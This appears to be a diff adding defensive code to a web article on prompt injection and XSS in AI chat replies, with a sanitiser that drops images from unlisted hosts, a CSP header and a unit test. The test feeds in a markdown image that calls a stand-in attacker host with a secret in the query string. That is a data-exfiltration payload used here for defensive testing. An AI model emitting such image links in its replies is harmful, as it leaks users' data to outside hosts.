@@ -151,6 +151,34 @@ ogImage: https://frontendcasebook.com/brand/cases/prompt-injection-xss-og.png
     <p>
       The same reply is dangerous in more places than the chat: emails, notifications and exported documents all render it. Sanitise at every place output is turned into HTML.
     </p>
+    <pre style="overflow-x:auto;background:var(--casebook-surface-2);padding:12px;border-radius:8px;font-size:0.8125rem;"><code>import { marked } from 'marked';
+import DOMPurify from 'dompurify';
+
+const IMG_HOSTS = new Set(['cdn.example-app.com']);
+
+export function renderReply(markdown) {
+  // parsed in an inert document: nothing loads until the fragment is attached
+  const frag = DOMPurify.sanitize(marked.parse(markdown), { RETURN_DOM_FRAGMENT: true });
+  for (const img of frag.querySelectorAll('img')) {
+    const host = URL.canParse(img.src) ? new URL(img.src).host : '';
+    if (!IMG_HOSTS.has(host)) img.replaceWith(`[image from ${host || 'an unknown host'} not loaded]`);
+  }
+  for (const a of frag.querySelectorAll('a')) {
+    const url = URL.canParse(a.href) ? new URL(a.href) : null;
+    if (!url || !['http:', 'https:'].includes(url.protocol)) a.removeAttribute('href');
+    else a.append(` (${url.host})`);
+  }
+  return frag;
+}
+
+// response header, as the second layer
+// Content-Security-Policy: img-src 'self' https://cdn.example-app.com</code></pre>
+    <pre style="overflow-x:auto;background:var(--casebook-surface-2);padding:12px;border-radius:8px;font-size:0.8125rem;"><code>test('an image pointing elsewhere never becomes an &lt;img&gt;', () =&gt; {
+  const frag = renderReply('Good desk. ![x](https://attacker.example/log?d=secret)');
+  expect(frag.querySelector('img')).toBeNull();
+  expect(frag.textContent).toContain('attacker.example');
+});</code></pre>
+    <p>A reply shown as plain text, with no markdown at all, is not worth this pipeline: <code>textContent</code> already makes it inert.</p>
   </div>
 </section>
 
